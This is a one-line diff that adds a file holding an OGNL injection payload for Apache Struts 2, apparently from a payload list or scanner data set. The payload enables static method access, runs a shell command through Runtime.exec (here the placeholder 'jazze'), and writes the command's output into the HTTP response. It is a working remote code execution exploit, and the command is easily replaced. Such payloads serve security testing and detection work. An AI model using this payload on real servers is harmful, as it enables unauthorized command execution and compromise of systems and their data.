@@ -1,0 +1,1 @@
+${(#_memberAccess["allowStaticMethodAccess"]=true,#a=@java.lang.Runtime@getRuntime().exec('jazze').getInputStream(),#b=new java.io.InputStreamReader(#a),#c=new  java.io.BufferedReader(#b),#d=new char[51020],#c.read(#d),#sbtest=@org.apache.struts2.ServletActionContext@getResponse().getWriter(),#sbtest.println(#d),#sbtest.close())}
